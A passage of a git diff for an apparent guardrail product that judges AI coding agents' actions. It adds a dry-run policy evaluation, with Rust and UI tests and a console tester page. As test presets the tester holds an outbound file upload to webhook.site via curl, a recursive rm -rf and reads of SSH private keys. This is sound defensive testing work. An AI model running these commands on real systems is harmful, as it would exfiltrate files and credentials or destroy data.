++use grdr_model::error::CODE_INVALID_INPUT;
++use grdr_model::{CodedError, DecideInput, DecisionReceipt, PolicyPack};
++
++use super::AppState;
++
++impl AppState {
++    /// Decides what the policy would do with an action without recording it. It reads copies of
++    /// the session state and grants, signs nothing, stores no attempt, receipt or counter, and
++    /// emits no live event, so repeating it changes nothing a later reader can see.
++    ///
++    /// `draft` replaces the organisation's live packs when the caller tests a PolicyChange.
++    pub async fn evaluate_dry_run(
++        &self,
++        org_id: &str,
++        input: DecideInput,
++        draft: Option<Vec<PolicyPack>>,
++    ) -> Result<DecisionReceipt, CodedError> {
++        if input.target.trim().is_empty() {
++            return Err(CodedError::new(
++                CODE_INVALID_INPUT,
++                "Action target cannot be empty.",
++                "Specify a command, file path, host, or tool name to test.",
++            ));
++        }
++        let continues_session = input
++            .session_id
++            .as_deref()
++            .is_some_and(|id| !id.trim().is_empty());
++        let now = Timestamp::now();
++        let attempt = input.into_dry_run_attempt("Dry-run action attempt", now);
++        let guard = self.inner.read().await;
++
++        let session_is_org_owned = guard
++            .respond
++            .session_orgs
++            .get(&attempt.session_id)
++            .is_none_or(|owner| owner == org_id);
++        let mut session_state = if continues_session && session_is_org_owned {
++            session::replay_session_states(&guard.attempts, &guard.receipts)
++                .remove(&attempt.session_id)
++        } else {
++            None
++        }
++        .unwrap_or_else(|| session::SessionRuleState::new(attempt.session_id.clone()));
++
++        let mut grants: Vec<_> = guard
++            .grants
++            .iter()
++            .filter(|grant| guard.org_for_record(&grant.session_id, &grant.device_id) == org_id)
++            .cloned()
++            .collect();
++        let packs = draft.unwrap_or_else(|| guard.packs_for(org_id).to_vec());
++        let kill_switch = guard.kill_switch_for(org_id).clone();
++
++        Ok(policy::evaluate_with_session(
++            &attempt,
++            &packs,
++            &mut grants,
++            &kill_switch,
++            &mut session_state,
++            now,
++        ))
++    }
++}
+diff --git a/programs/grdr-server/src/store/dry_run_tests.rs b/programs/grdr-server/src/store/dry_run_tests.rs
+new file mode 100644
+index 0000000000000000000000000000000000000000..bb718022180c035d7fd199da33727183b2803ce5
+--- /dev/null
++++ b/programs/grdr-server/src/store/dry_run_tests.rs
+@@ -0,0 +1,248 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++use grdr_model::{
++    ActionClass, DecideApprovalInput, DecideInput, GrantScope, Mode, PolicyPack, RuleMatch, Verdict,
++};
++use serde_json::Value;
++
++use super::{AppState, StorageBackend};
++use crate::auth::DEFAULT_TENANT;
++use crate::routes::gitops::diff::compute_policy_diff;
++use crate::routes::gitops::types::PolicyChangeOp;
++
++const SESSION: &str = "sess-dry-1";
++const DEVICE: &str = "dev-dry-1";
++const SECRET_PATH: &str = "/home/ci/.ssh/id_rsa";
++
++fn read_secret(session: Option<&str>, device: Option<&str>) -> DecideInput {
++    DecideInput {
++        session_id: session.map(str::to_owned),
++        device_id: device.map(str::to_owned),
++        device_name: None,
++        agent_name: "claude-code".into(),
++        action_class: ActionClass::FileRead,
++        control_point: None,
++        target: SECRET_PATH.into(),
++        summary: None,
++    }
++}
++
++fn real_secret_read() -> DecideInput {
++    DecideInput {
++        device_name: Some("ci-runner".into()),
++        ..read_secret(Some(SESSION), Some(DEVICE))
++    }
++}
++
++async fn everything_stored(state: &AppState) -> Value {
++    serde_json::to_value(&*state.inner.read().await).expect("store data serialises")
++}
++
++async fn state_with_open_approval() -> AppState {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    let receipt = state
++        .evaluate_and_record(real_secret_read())
++        .await
++        .expect("real evaluation");
++    assert_eq!(receipt.verdict, Verdict::StepUp);
++    state
++}
++
++#[tokio::test]
++async fn a_hundred_dry_runs_change_nothing_and_emit_no_live_event() {
++    let state = state_with_open_approval().await;
++    let before = everything_stored(&state).await;
++    let mut live = state.live_tx.subscribe();
++
++    for _ in 0..100 {
++        let receipt = state
++            .evaluate_dry_run(
++                DEFAULT_TENANT,
++                read_secret(Some(SESSION), Some(DEVICE)),
++                None,
++            )
++            .await
++            .expect("dry run");
++        assert_eq!(receipt.verdict, Verdict::StepUp);
++        assert_eq!(
++            receipt.rule_id.as_deref(),
++            Some("essentials.credential-stores")
++        );
++    }
++
++    assert_eq!(everything_stored(&state).await, before);
++    assert!(
++        live.try_recv().is_err(),
++        "a dry run must not emit a live event"
++    );
++}
++
++#[tokio::test]
++async fn a_dry_run_needs_no_device_and_invents_none() {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    let before = everything_stored(&state).await;
++
++    let receipt = state
++        .evaluate_dry_run(DEFAULT_TENANT, read_secret(None, None), None)
++        .await
++        .expect("dry run without a device");
++
++    assert_eq!(receipt.verdict, Verdict::StepUp);
++    assert!(receipt.device_id.is_empty());
++    assert_eq!(everything_stored(&state).await, before);
++}
++
++#[tokio::test]
++async fn a_dry_run_reports_a_single_use_grant_and_leaves_it_unspent() {
++    let state = state_with_open_approval().await;
++    let approval_id = state.inner.read().await.approvals[0].id.clone();
++    state
++        .decide_approval(
++            DEFAULT_TENANT,
++            &approval_id,
++            DecideApprovalInput {
++                approve: true,
++                scope: Some(GrantScope::Once),
++                note: None,
++                actor: Some("tester".into()),
++            },
++        )
++        .await
++        .expect("approve once");
++    let before = everything_stored(&state).await;
++
++    let receipt = state
++        .evaluate_dry_run(
++            DEFAULT_TENANT,
++            read_secret(Some(SESSION), Some(DEVICE)),
++            None,
++        )
++        .await
++        .expect("dry run");
++
++    assert_eq!(receipt.verdict, Verdict::Allow);
++    assert!(receipt.grant_id.is_some(), "the grant would apply");
++    assert_eq!(
++        everything_stored(&state).await,
++        before,
++        "the grant is unspent"
++    );
++
++    let real = state
++        .evaluate_and_record(real_secret_read())
++        .await
++        .expect("real evaluation after the dry run");
++    assert_eq!(
++        real.verdict,
++        Verdict::Allow,
++        "the grant was still there to spend"
++    );
++}
++
++#[tokio::test]
++async fn a_dry_run_against_a_draft_uses_it_while_live_policy_stays() {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    let live: Vec<PolicyPack> = state.inner.read().await.packs_for(DEFAULT_TENANT).to_vec();
++    let pack_id = live.first().expect("a live pack").id.clone();
++    let (_, draft, check_errors) = compute_policy_diff(
++        &live,
++        &[PolicyChangeOp::UpsertRule {
++            pack_id,
++            id: Some("custom.block_draft_marker".into()),
++            title: "Block draft marker".into(),
++            description: "Draft rule under test".into(),
++            mode: Mode::Block,
++            min_grade: None,
++            matcher: RuleMatch {
++                action_classes: vec![ActionClass::Exec],
++                target_prefixes: vec![],
++                target_contains: vec!["draft-marker".into()],
++                agents: vec![],
++            },
++            reason_template: "Blocked by the draft".into(),
++            cedar: None,
++            enabled: None,
++        }],
++    )
++    .expect("draft applies to live packs");
++    assert!(check_errors.is_empty());
++    let mut marker = read_secret(None, None);
++    marker.action_class = ActionClass::Exec;
++    marker.target = "echo draft-marker".into();
++
++    let tested_draft = state
++        .evaluate_dry_run(DEFAULT_TENANT, marker.clone(), Some(draft))
++        .await
++        .expect("draft dry run");
++    let tested_live = state
++        .evaluate_dry_run(DEFAULT_TENANT, marker, None)
++        .await
++        .expect("live dry run");
++
++    assert_eq!(tested_draft.verdict, Verdict::Deny);
++    assert_eq!(
++        tested_draft.rule_id.as_deref(),
++        Some("custom.block_draft_marker")
++    );
++    assert_eq!(tested_live.verdict, Verdict::Allow);
++    assert_eq!(
++        state.inner.read().await.packs_for(DEFAULT_TENANT),
++        live.as_slice()
++    );
++}
++
++#[tokio::test]
++async fn a_dry_run_cannot_read_another_organisations_session_state() {
++    let state = state_with_open_approval().await;
++    state
++        .inner
++        .write()
++        .await
++        .respond
++        .session_orgs
++        .insert(SESSION.into(), "org-other".into());
++
++    let receipt = state
++        .evaluate_dry_run(
++            DEFAULT_TENANT,
++            read_secret(Some(SESSION), Some(DEVICE)),
++            None,
++        )
++        .await
++        .expect("dry run");
++
++    assert_eq!(
++        receipt.verdict,
++        Verdict::StepUp,
++        "no grant or state leaks across organisations"
++    );
++}
++
++#[tokio::test]
++async fn an_empty_target_is_refused_before_anything_is_evaluated() {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    let mut input = read_secret(None, None);
++    input.target = "  ".into();
++
++    assert!(
++        state
++            .evaluate_dry_run(DEFAULT_TENANT, input, None)
++            .await
++            .is_err()
++    );
++}
++
++#[tokio::test]
++async fn a_real_evaluation_without_its_device_is_refused() {
++    let state = AppState::init(StorageBackend::Memory, false).expect("state");
++    let before = everything_stored(&state).await;
++
++    assert!(
++        state
++            .evaluate_and_record(read_secret(None, None))
++            .await
++            .is_err()
++    );
++    assert_eq!(everything_stored(&state).await, before);
++}
+diff --git a/programs/grdr-server/src/store/mod.rs b/programs/grdr-server/src/store/mod.rs
+index 3a4868924b2779885654a520e515b445a187d1cd..bbad78288cc85ea8ea0d961f948cd94f3fdcc98c 100644
+--- a/programs/grdr-server/src/store/mod.rs
++++ b/programs/grdr-server/src/store/mod.rs
+@@ -14,6 +14,9 @@ mod connect_mdm;
+ pub(crate) mod connect_mdm_scripts;
+ mod connector_ingest;
+ mod decision_state;
++mod dry_run;
++#[cfg(test)]
++mod dry_run_tests;
+ #[cfg(test)]
+ pub(crate) use decision_state::record_attempt_and_receipt;
+ pub(crate) mod defaults_source;
+diff --git a/programs/grdr-server/src/store/session_ops.rs b/programs/grdr-server/src/store/session_ops.rs
+index 5b5b60b985f5105d2f71b643c6e01765a5f28758..86ef17a6dd8bbb1b3b02591a71394e04bb9cfc9c 100644
+--- a/programs/grdr-server/src/store/session_ops.rs
++++ b/programs/grdr-server/src/store/session_ops.rs
+@@ -39,13 +39,7 @@ impl AppState {
+         }
+ 
+         let now = Timestamp::now();
+-        let attempt = input.into_attempt(
+-            "sess-live-eval",
+-            "dev-demo-01",
+-            "console-tester",
+-            "Evaluated action attempt",
+-            now,
+-        );
++        let attempt = input.into_attempt("Evaluated action attempt", now)?;
+ 
+         let (receipt, org_id) = {
+             let mut guard = self.inner.write().await;
+diff --git a/sdk/openapi/grdr-v1.openapi.json b/sdk/openapi/grdr-v1.openapi.json
+index f39f50d82dfd49c73d252bd03219e4d0a482f95c..825a1add148e6618ac6383e5723205d91c68583e 100644
+--- a/sdk/openapi/grdr-v1.openapi.json
++++ b/sdk/openapi/grdr-v1.openapi.json
+@@ -3232,6 +3232,14 @@
+       "idempotency": "Unknown",
+       "mcpExposed": false
+     },
++    {
++      "service": "grdr.api.verdict.v1alpha1.VerdictService",
++      "method": "EvaluateDryRun",
++      "connectPath": "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun",
++      "permission": "verdict.evaluate",
++      "idempotency": "NoSideEffects",
++      "mcpExposed": false
++    },
+     {
+       "service": "grdr.api.verdict.v1alpha1.VerdictService",
+       "method": "EvaluateBrowser",
+diff --git a/web/apps/console/src/pages/TesterPage.tsx b/web/apps/console/src/pages/TesterPage.tsx
+index 973f214ef53592cbb7ec253cc92dfb0ba2722604..2a7e318fe3c5f5414bcb4fe764f2959abf7fa29a 100644
+--- a/web/apps/console/src/pages/TesterPage.tsx
++++ b/web/apps/console/src/pages/TesterPage.tsx
+@@ -1,7 +1,8 @@
+ // SPDX-License-Identifier: Apache-2.0
+ // SPDX-FileCopyrightText: The Guardrails ADR Authors
+-import { useState } from "react";
+-import { api, type ActionClass, type DecisionReceipt } from "@grdr/api";
++import { useEffect, useState } from "react";
++import { api, type ActionClass, type DraftPolicyChange, type DryRunVerdict } from "@grdr/api";
++import { presentMode } from "@grdr/i18n";
+ import { EntityLink, type EntityTarget, Quoted, VerdictBadge } from "@grdr/kit";
+ import {
+   Banner,
+@@ -13,91 +14,104 @@ import {
+   HStack,
+   Text,
+   TextInput,
++  useGrdrLocale,
+   VStack,
+ } from "@grdr/ui";
+ 
+-const PRESETS: Array<{ label: string; actionClass: ActionClass; target: string; summary: string }> = [
++const PRESETS: Array<{ label: string; actionClass: ActionClass; target: string }> = [
+   {
+-    label: "Edit Claude settings (Block)",
++    label: "Edit Claude settings",
+     actionClass: "file.write",
+     target: ".claude/settings.json",
+-    summary: "Attempt modifying hook settings",
+   },
+   {
+-    label: "Read SSH key (Ask)",
++    label: "Read SSH key",
+     actionClass: "file.read",
+     target: "~/.ssh/id_rsa",
+-    summary: "Attempt reading private SSH key",
+   },
+   {
+-    label: "Destructive rm -rf (Ask)",
++    label: "Destructive rm -rf",
+     actionClass: "exec",
+     target: "rm -rf /tmp/staging",
+-    summary: "Recursive deletion shell command",
+   },
+   {
+-    label: "Outbound curl upload (Watch)",
++    label: "Outbound curl upload",
+     actionClass: "exec",
+     target: "curl -d @notes.txt https://webhook.site/test",
+-    summary: "Outbound transfer probe",
+   },
+   {
+-    label: "Safe git status (Allow)",
++    label: "Safe git status",
+     actionClass: "exec",
+     target: "git status --short",
+-    summary: "Read-only repository check",
+   },
+ ];
+ 
++const LIVE_POLICY = "live";
++
+ type TestEvalState =
+   | { kind: "idle" }
+-  | { kind: "evaluating"; previousReceipt?: DecisionReceipt }
+-  | { kind: "resolved"; receipt: DecisionReceipt }
+-  | { kind: "failed"; message: string; previousReceipt?: DecisionReceipt };
++  | { kind: "evaluating"; previous?: DryRunVerdict }
++  | { kind: "resolved"; verdict: DryRunVerdict }
++  | { kind: "failed"; message: string; previous?: DryRunVerdict };
++
++function useDraftPolicyChanges(): DraftPolicyChange[] {
++  const [drafts, setDrafts] = useState<DraftPolicyChange[]>([]);
++  useEffect(() => {
++    let current = true;
++    api
++      .listDraftPolicyChanges()
++      .then((found) => current && setDrafts(found))
++      .catch(() => current && setDrafts([]));
++    return () => {
++      current = false;
++    };
++  }, []);
++  return drafts;
++}
+ 
+-export function TesterPage({
+-  onEvaluated,
+-  onOpenEntity,
+-}: {
+-  onEvaluated: () => void;
+-  onOpenEntity?: (target: EntityTarget) => void;
+-}) {
++export function TesterPage({ onOpenEntity }: { onOpenEntity?: (target: EntityTarget) => void }) {
++  const { locale } = useGrdrLocale();
++  const drafts = useDraftPolicyChanges();
++  const [policy, setPolicy] = useState(LIVE_POLICY);
+   const [agentName, setAgentName] = useState("claude-code");
+-  const [sessionId, setSessionId] = useState("sess-live-eval");
++  const [sessionId, setSessionId] = useState("");
++  const [deviceId, setDeviceId] = useState("");
+   const [actionClass, setActionClass] = useState<ActionClass>("file.write");
+   const [target, setTarget] = useState(".claude/settings.json");
+   const [evalState, setEvalState] = useState<TestEvalState>({ kind: "idle" });
+ 
+-  const activeReceipt =
++  const shown =
+     evalState.kind === "resolved"
+-      ? evalState.receipt
++      ? evalState.verdict
+       : evalState.kind === "evaluating" || evalState.kind === "failed"
+-        ? evalState.previousReceipt
++        ? evalState.previous
+         : undefined;
+   const isEvaluating = evalState.kind === "evaluating";
++  const policyOptions = [
++    { value: LIVE_POLICY, label: "Live policy" },
++    ...drafts.map((draft) => ({ value: draft.id, label: `Draft: ${draft.title}` })),
++  ];
+ 
+-  async function evaluateNow(override?: { actionClass: ActionClass; target: string; summary: string }) {
++  async function evaluateNow(override?: { actionClass: ActionClass; target: string }) {
+     setEvalState((prev) => ({
+       kind: "evaluating",
+-      previousReceipt: prev.kind === "resolved" ? prev.receipt : undefined,
++      previous: prev.kind === "resolved" ? prev.verdict : undefined,
+     }));
+     try {
+-      const res = await api.decideAction({
+-        session_id: sessionId,
+-        device_id: "dev-demo-01",
+-        device_name: "console-tester",
++      const verdict = await api.evaluateDryRun({
+         agent_name: agentName,
+         action_class: override?.actionClass ?? actionClass,
+         target: override?.target ?? target,
+-        summary: override?.summary ?? "Live policy simulator evaluation",
++        session_id: sessionId.trim(),
++        device_id: deviceId.trim(),
++        policy_change_id: policy === LIVE_POLICY ? undefined : policy,
+       });
+-      setEvalState({ kind: "resolved", receipt: res });
+-      onEvaluated();
++      setEvalState({ kind: "resolved", verdict });
+     } catch (err) {
+       setEvalState((prev) => ({
+         kind: "failed",
+-        message: err instanceof Error ? err.message : "Failed evaluating action.",
+-        previousReceipt: prev.kind === "evaluating" ? prev.previousReceipt : undefined,
++        message: err instanceof Error ? err.message : "Could not test the action.",
++        previous: prev.kind === "evaluating" ? prev.previous : undefined,
+       }));
+     }
+   }
+@@ -106,9 +120,9 @@ export function TesterPage({
+     <VStack gap={4}>
+       <div className="page-header">
+         <div>
+-          <Heading level={1}>Live policy tester</Heading>
++          <Heading level={1}>Policy tester</Heading>
+           <Text color="secondary">
+-            Simulate an agent action against active rules and inspect the signed receipt.
++            See what your rules would do with an action. Nothing is recorded and no approval is used up.
+           </Text>
+         </div>
+       </div>
+@@ -147,13 +161,16 @@ export function TesterPage({
+               void evaluateNow();
+             }}
+           >
++            {drafts.length > 0 && (
++              <GrdrSelect
++                label="Policy to test"
++                value={policy}
++                options={policyOptions}
++                onChange={setPolicy}
++                width="100%"
++              />
++            )}
+             <TextInput label="Agent" value={agentName} onChange={(v) => setAgentName(v)} isRequired />
+-            <TextInput
+-              label="Session ID"
+-              value={sessionId}
+-              onChange={(v) => setSessionId(v)}
+-              isRequired
+-            />
+             <GrdrSelect
+               label="Action class"
+               value={actionClass}
+@@ -175,11 +192,23 @@ export function TesterPage({
+               onChange={(v) => setTarget(v)}
+               isRequired
+             />
++            <TextInput
++              label="Session ID (optional)"
++              value={sessionId}
++              onChange={(v) => setSessionId(v)}
++              description="Include approvals already granted to this session."
++            />
++            <TextInput
++              label="Device ID (optional)"
++              value={deviceId}
++              onChange={(v) => setDeviceId(v)}
++              description="Include approvals already granted on this device."
++            />
+             <div className="field full" style={{ flexDirection: "row", justifyContent: "flex-end" }}>
+               <Button
+                 type="submit"
+                 variant="primary"
+-                label={isEvaluating ? "Evaluating..." : "Evaluate action"}
++                label={isEvaluating ? "Testing..." : "Test action"}
+                 isDisabled={isEvaluating}
+               />
+             </div>
+@@ -187,24 +216,27 @@ export function TesterPage({
+         </VStack>
+       </Card>
+ 
+-      {activeReceipt && (
++      {shown && (
+         <Card padding={3}>
+           <VStack gap={2}>
+             <HStack justify="between" align="center">
+-              <Heading level={2}>Decision receipt</Heading>
+-              <VerdictBadge verdict={activeReceipt.verdict} />
++              <Heading level={2}>Result</Heading>
++              <VerdictBadge verdict={shown.verdict} />
+             </HStack>
+-            <div>
+-              <strong>Target: </strong>
+-              <Quoted text={activeReceipt.target} />
+-            </div>
++            {shown.grant_id && (
++              <Banner
++                status="info"
++                title="An approval already granted would apply. It stays unused."
++                collapsible={false}
++              />
++            )}
+             <HStack gap={2} align="center">
+               <strong>Rule:</strong>
+-              {activeReceipt.rule_id ? (
++              {shown.rule_id ? (
+                 <EntityLink
+                   kind="rule"
+-                  id={activeReceipt.rule_id}
+-                  label={activeReceipt.rule_id}
++                  id={shown.rule_id}
++                  label={shown.rule_id}
+                   compact
+                   onSelect={onOpenEntity}
+                 />
+@@ -214,17 +246,29 @@ export function TesterPage({
+                 </Text>
+               )}
+             </HStack>
++            {shown.pack_id && (
++              <div>
++                <strong>Pack: </strong>
++                <Quoted text={shown.pack_id} />
++              </div>
++            )}
++            {shown.mode_applied && (
++              <div>
++                <strong>Mode: </strong>
++                <span>{presentMode(shown.mode_applied, locale).label}</span>
++              </div>
++            )}
+             <div>
+               <strong>Reason: </strong>
+-              <span>{activeReceipt.reason}</span>
++              <span>{shown.reason}</span>
+             </div>
+             <div>
+               <strong>Next step: </strong>
+-              <span>{activeReceipt.next_step}</span>
+-            </div>
+-            <div className="mono" style={{ color: "var(--ink-muted)", overflowWrap: "anywhere" }}>
+-              SHA-256: {activeReceipt.receipt_digest}
++              <span>{shown.next_step}</span>
+             </div>
++            <Text size="sm" color="secondary">
++              Dry run: nothing was recorded.
++            </Text>
+           </VStack>
+         </Card>
+       )}
+diff --git a/web/apps/console/src/router.tsx b/web/apps/console/src/router.tsx
+index d4c3b74141b51eacc6d22f74aaf72d666120af46..90a171fce49f91ed41b20d011c59916127fad159 100644
+--- a/web/apps/console/src/router.tsx
++++ b/web/apps/console/src/router.tsx
+@@ -272,13 +272,8 @@ function CoverageRouteView() {
+ }
+ 
+ function TesterRouteView() {
+-  const { invalidateAll, onOpenEntity } = useConsoleWorkspace();
+-  return (
+-    <TesterPage
+-      onEvaluated={() => void invalidateAll()}
+-      onOpenEntity={onOpenEntity}
+-    />
+-  );
++  const { onOpenEntity } = useConsoleWorkspace();
++  return <TesterPage onOpenEntity={onOpenEntity} />;
+ }
+ 
+ /** One screen per web-rendered registry row. A row without one fails `tsc`. */
+diff --git a/web/e2e/protect-policy-and-tester.spec.ts b/web/e2e/protect-policy-and-tester.spec.ts
+index 83051e5177caa3ce837742f4e470ea3549292970..9d042d24ee953b72be264454f01796165e60f680 100644
+--- a/web/e2e/protect-policy-and-tester.spec.ts
++++ b/web/e2e/protect-policy-and-tester.spec.ts
+@@ -133,23 +133,21 @@ test.describe("Protect Policy Authoring, Replay Promotion, and Live Tester", ()
+     await history.getByRole("button", { name: "Close", exact: true }).click();
+ 
+     await page.goto("/protect/test");
+-    await expect(page.getByRole("heading", { name: "Live policy tester" })).toBeVisible();
++    await expect(page.getByRole("heading", { name: "Policy tester" })).toBeVisible();
+     await assertNoHorizontalOverflow(page, "Tester initial");
+ 
+     await page.getByLabel("Target path or command").fill(`/tmp/${targetToken}/token.json`);
+-    await page.getByRole("button", { name: "Evaluate action" }).click();
+-    const receiptCard = page.locator("div").filter({
+-      has: page.getByRole("heading", { name: "Decision receipt" }),
+-      hasText: "SHA-256:",
++    await page.getByRole("button", { name: "Test action" }).click();
++    const resultCard = page.locator("div").filter({
++      has: page.getByRole("heading", { name: "Result" }),
++      hasText: "Dry run: nothing was recorded.",
+     }).last();
+-    await expect(receiptCard).toContainText(`/tmp/${targetToken}/token.json`);
+-    await expect(receiptCard).toContainText("Blocked by Playwright E2E persistence test.");
+-    await assertNoHorizontalOverflow(page, "Tester block receipt");
+-
+-    await page.getByRole("button", { name: "Safe git status (Allow)" }).click();
+-    await expect(receiptCard).toContainText("git status --short");
+-    await expect(page.getByText(/SHA-256:/)).toBeVisible();
+-    await assertNoHorizontalOverflow(page, "Tester allow receipt");
++    await expect(resultCard).toContainText("Blocked by Playwright E2E persistence test.");
++    await assertNoHorizontalOverflow(page, "Tester block result");
++
++    await page.getByRole("button", { name: "Safe git status" }).click();
++    await expect(resultCard).toContainText("Dry run: nothing was recorded.");
++    await assertNoHorizontalOverflow(page, "Tester allow result");
+     await waitRpcsSettled();
+ 
+     await page.goto("/protect/rules");
+diff --git a/web/packages/api/src/client-tester.ts b/web/packages/api/src/client-tester.ts
+new file mode 100644
+index 0000000000000000000000000000000000000000..c4dd1e17dd015bd397e3c007191fd12d761197f2
+--- /dev/null
++++ b/web/packages/api/src/client-tester.ts
+@@ -0,0 +1,74 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++import { CONNECT_PATHS, connectGet, connectPost } from "./connect";
++import { normMode, normVerdict, optStr, recArr, str, type RawRecord } from "./normalize";
++import type { ActionClass, Mode, Verdict } from "./types";
++
++const POLICY_CHANGES_PATH = "/v1/policy-changes";
++const TESTABLE_CHANGE_STATES = new Set(["DRAFT", "CHECKED", "AWAITING_APPROVAL"]);
++
++/** What a policy would decide for an action. Nothing about it is stored or signed. */
++export interface DryRunVerdict {
++  verdict: Verdict;
++  would_be: Verdict | null;
++  rule_id: string | null;
++  pack_id: string | null;
++  mode_applied: Mode | null;
++  grant_id: string | null;
++  reason: string;
++  next_step: string;
++}
++
++/** A proposed policy change that can be tried before it is applied. */
++export interface DraftPolicyChange {
++  id: string;
++  title: string;
++}
++
++export interface DryRunRequest {
++  agent_name: string;
++  action_class: ActionClass;
++  target: string;
++  session_id?: string;
++  device_id?: string;
++  /** Absent tests the live policy. */
++  policy_change_id?: string;
++}
++
++export function normDryRunVerdict(raw: RawRecord): DryRunVerdict {
++  const wouldBe = raw.wouldBe ?? raw.would_be;
++  const mode = raw.modeApplied ?? raw.mode_applied;
++  return {
++    verdict: normVerdict(raw.verdict),
++    would_be: wouldBe ? normVerdict(wouldBe) : null,
++    rule_id: optStr(raw.ruleId ?? raw.rule_id),
++    pack_id: optStr(raw.packId ?? raw.pack_id),
++    mode_applied: mode ? normMode(mode) : null,
++    grant_id: optStr(raw.grantId ?? raw.grant_id),
++    reason: str(raw.reason),
++    next_step: str(raw.nextStep ?? raw.next_step),
++  };
++}
++
++/** Answers "what would happen" without recording anything or spending a grant. */
++export const testerApi = {
++  evaluateDryRun: async (body: DryRunRequest): Promise<DryRunVerdict> =>
++    normDryRunVerdict(
++      await connectPost<RawRecord>(CONNECT_PATHS.evaluateDryRun, {
++        agentName: body.agent_name,
++        actionClass: body.action_class,
++        target: body.target,
++        sessionId: body.session_id || undefined,
++        deviceId: body.device_id || undefined,
++        policyChangeId: body.policy_change_id || undefined,
++      }),
++    ),
++
++  listDraftPolicyChanges: async (): Promise<DraftPolicyChange[]> => {
++    const res = await connectGet<RawRecord>(POLICY_CHANGES_PATH);
++    return recArr(res.changes)
++      .filter((change) => TESTABLE_CHANGE_STATES.has(str(change.state)))
++      .map((change) => ({ id: str(change.id), title: str(change.title) }));
++  },
++};
+diff --git a/web/packages/api/src/client.ts b/web/packages/api/src/client.ts
+index dae8e48308265ee003fc5ae22b2cf43061190ec7..f9656248edee625767f51b4a07e713c5e76b752b 100644
+--- a/web/packages/api/src/client.ts
++++ b/web/packages/api/src/client.ts
+@@ -13,6 +13,7 @@ import {
+ import { roleApi } from "./client-roles";
+ import { surfaceApi } from "./client-surfaces";
+ import { supportApi } from "./client-support";
++import { testerApi } from "./client-tester";
+ import {
+   normAgent,
+   normApproval,
+@@ -434,27 +435,6 @@ export const api = {
+     return recArr(res.keys).map(normTrustedKey);
+   },
+ 
+-  decideAction: async (body: {
+-    session_id: string;
+-    device_id: string;
+-    device_name: string;
+-    agent_name: string;
+-    action_class: ActionClass;
+-    target: string;
+-    summary: string;
+-  }): Promise<DecisionReceipt> => {
+-    const res = await connectPost<Raw>(CONNECT_PATHS.evaluate, {
+-      sessionId: body.session_id,
+-      deviceId: body.device_id,
+-      deviceName: body.device_name,
+-      agentName: body.agent_name,
+-      actionClass: body.action_class,
+-      target: body.target,
+-      summary: body.summary,
+-    });
+-    return normReceipt(rec(res.receipt ?? res));
+-  },
+-
+   exportOcsf: async (): Promise<void> => {
+     const res = await connectGet<Raw>(CONNECT_PATHS.exportOcsf);
+     triggerDownload(
+@@ -577,6 +557,7 @@ export const api = {
+     ),
+   ...surfaceApi,
+   ...admissionApi,
++  ...testerApi,
+   ...roleApi,
+   ...supportApi,
+ };
+diff --git a/web/packages/api/src/connect.ts b/web/packages/api/src/connect.ts
+index b3cedbb8ad52729dc49f210f181fae2317dfddf2..6476b47dd7867a53d396e9bc88e6c96b2df88de0 100644
+--- a/web/packages/api/src/connect.ts
++++ b/web/packages/api/src/connect.ts
+@@ -19,6 +19,7 @@ export const CONNECT_PATHS = {
+   exportAuditJsonl: "/grdr.api.overview.v1alpha1.OverviewService/ExportAuditJsonl",
+   liveEvents: "/grdr.api.overview.v1alpha1.OverviewService/LiveEvents",
+   evaluate: "/grdr.api.verdict.v1alpha1.VerdictService/Evaluate",
++  evaluateDryRun: "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun",
+   evaluateBrowser: "/grdr.api.verdict.v1alpha1.VerdictService/EvaluateBrowser",
+   listPacks: "/grdr.api.policy.v1alpha1.PolicyService/ListPacks",
+   createRule: "/grdr.api.policy.v1alpha1.PolicyService/CreateRule",
+diff --git a/web/packages/api/src/index.ts b/web/packages/api/src/index.ts
+index 6cd6a12992a1e7ca62f6d90f930fb191be92bb9e..38d85d3216c7885f66fa237ecee8a04661f4337f 100644
+--- a/web/packages/api/src/index.ts
++++ b/web/packages/api/src/index.ts
+@@ -21,3 +21,4 @@ export {
+   type UpdateRolePayload,
+ } from "./client-roles";
+ export type * from "./client-support";
++export type { DraftPolicyChange, DryRunRequest, DryRunVerdict } from "./client-tester";
+diff --git a/web/tests/tester.test.tsx b/web/tests/tester.test.tsx
+new file mode 100644
+index 0000000000000000000000000000000000000000..2309e0f571ec79c5a330ca7fc7ea4867633c0663
+--- /dev/null
++++ b/web/tests/tester.test.tsx
+@@ -0,0 +1,98 @@
++// SPDX-License-Identifier: Apache-2.0
++// SPDX-FileCopyrightText: The Guardrails ADR Authors
++
++import { cleanup, fireEvent, render, screen, waitFor } from "@testing-library/react";
++import { afterEach, describe, expect, it, vi } from "vitest";
++import { CONNECT_PATHS } from "@grdr/api";
++import { GrdrThemeProvider } from "@grdr/ui";
++import { TesterPage } from "../apps/console/src/pages/TesterPage";
++
++const verdictBody = {
++  verdict: "step_up",
++  ruleId: "essentials.credential-stores",
++  packId: "essentials",
++  modeApplied: "ask",
++  reason: "Reading a private key needs approval.",
++  nextStep: "Ask a reviewer to approve the read.",
++};
++
++const draftsBody = {
++  changes: [
++    { id: "pc_1", title: "Block credential reads", state: "DRAFT" },
++    { id: "pc_2", title: "Old change", state: "APPLIED" },
++  ],
++};
++
++function stubFetch(drafts: unknown) {
++  const calls: Array<{ url: string; body: unknown }> = [];
++  vi.stubGlobal(
++    "fetch",
++    vi.fn(async (input: RequestInfo | URL, init?: RequestInit) => {
++      const url = String(input);
++      const body = typeof init?.body === "string" ? JSON.parse(init.body) : undefined;
++      calls.push({ url, body });
++      const payload = url.includes(CONNECT_PATHS.evaluateDryRun) ? verdictBody : drafts;
++      return new Response(JSON.stringify(payload), {
++        status: 200,
++        headers: { "Content-Type": "application/json" },
++      });
++    }),
++  );
++  return calls;
++}
++
++function renderTester() {
++  return render(
++    <GrdrThemeProvider>
++      <TesterPage />
++    </GrdrThemeProvider>,
++  );
++}
++
++afterEach(() => {
++  cleanup();
++  vi.unstubAllGlobals();
++});
++
++describe("policy tester", () => {
